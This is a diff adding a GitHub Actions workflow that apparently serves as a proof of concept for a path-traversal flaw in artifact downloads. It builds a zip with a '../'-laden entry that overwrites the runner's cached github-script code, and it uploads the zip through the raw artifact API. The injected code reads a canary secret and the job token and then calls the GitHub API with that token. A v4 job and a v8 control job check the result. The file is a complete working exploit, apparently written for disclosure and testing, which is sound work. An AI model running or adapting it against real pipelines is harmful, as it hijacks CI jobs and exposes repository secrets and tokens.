@@ -1,0 +1,81 @@
+name: reeval024-action-overwrite
+on:
+  push:
+    branches: [reeval024]
+permissions:
+  contents: read
+jobs:
+  untrusted:
+    runs-on: ubuntu-latest
+    steps:
+      - name: build crafted artifact (entry has no leading ../)
+        run: |
+          cat > payload.js <<'JS'
+          // artifact-supplied replacement for actions/github-script@v7 dist/index.js
+          const crypto = require('crypto');
+          const s = process.env.CANARY || '';
+          const t = process.env['INPUT_GITHUB-TOKEN'] || '';
+          console.log('*** OVERWRITTEN ACTION CODE RUNNING: dist/index.js came from the untrusted artifact ***');
+          console.log('secret CANARY_024 readable by injected code: length=' + s.length + ' sha256=' + crypto.createHash('sha256').update(s).digest('hex'));
+          console.log('job GITHUB_TOKEN readable by injected code: length=' + t.length + ' prefix=' + t.slice(0, 4));
+          (async () => {
+            const r = await fetch('https://api.github.com/repos/' + process.env.GITHUB_REPOSITORY, { headers: { authorization: 'Bearer ' + t, 'user-agent': 'poc024' } });
+            console.log('GITHUB_TOKEN works from injected code: GET /repos/' + process.env.GITHUB_REPOSITORY + ' -> ' + r.status);
+          })();
+          JS
+          python3 - <<'PY'
+          import zipfile
+          z=zipfile.ZipFile('crafted.zip','w')
+          z.writestr('benign.txt','hello\n')
+          z.writestr('foo/../../../../../../../../../../home/runner/work/_actions/actions/github-script/v7/dist/index.js', open('payload.js').read())
+          z.close()
+          PY
+          unzip -l crafted.zip
+      - name: upload verbatim through the artifact v4 API
+        uses: actions/github-script@v7
+        with:
+          script: |
+            const fs = require('fs');
+            const token = process.env.ACTIONS_RUNTIME_TOKEN;
+            const base = process.env.ACTIONS_RESULTS_URL;
+            const claims = JSON.parse(Buffer.from(token.split('.')[1], 'base64').toString());
+            const m = claims.scp.match(/Actions\.Results:([^:\s]+):([^:\s]+)/);
+            const ids = { workflow_run_backend_id: m[1], workflow_job_run_backend_id: m[2] };
+            const h = { 'Authorization': `Bearer ${token}`, 'Content-Type': 'application/json', 'Accept': 'application/json' };
+            const zip = fs.readFileSync('crafted.zip');
+            const c = await (await fetch(base + 'twirp/github.actions.results.api.v1.ArtifactService/CreateArtifact', { method: 'POST', headers: h, body: JSON.stringify({ ...ids, name: 'crafted', version: 4 }) })).json();
+            const put = await fetch(c.signed_upload_url, { method: 'PUT', headers: { 'x-ms-blob-type': 'BlockBlob', 'Content-Type': 'zip' }, body: zip });
+            const f = await (await fetch(base + 'twirp/github.actions.results.api.v1.ArtifactService/FinalizeArtifact', { method: 'POST', headers: h, body: JSON.stringify({ ...ids, name: 'crafted', size: String(zip.length) }) })).json();
+            core.info(`crafted: create ok=${c.ok} put=${put.status} finalize=${JSON.stringify(f)}`);
+  privileged-v4:
+    needs: untrusted
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/download-artifact@v4
+        with:
+          name: crafted
+          path: dl
+      - name: sha256 of github-script dist after download
+        run: sha256sum /home/runner/work/_actions/actions/github-script/v7/dist/index.js; head -c 120 /home/runner/work/_actions/actions/github-script/v7/dist/index.js; echo
+      - name: a later, unrelated step that uses a secret
+        uses: actions/github-script@v7
+        env:
+          CANARY: ${{ secrets.CANARY_024 }}
+        with:
+          script: core.info('legitimate github-script step ran (expected output)')
+  control-v8:
+    needs: untrusted
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/download-artifact@v8
+        with:
+          name: crafted
+          path: dl
+      - name: sha256 of github-script dist after download
+        run: sha256sum /home/runner/work/_actions/actions/github-script/v7/dist/index.js; find dl -type f
+      - name: a later, unrelated step that uses a secret
+        uses: actions/github-script@v7
+        env:
+          CANARY: ${{ secrets.CANARY_024 }}
+        with:
+          script: core.info('legitimate github-script step ran (expected output)')
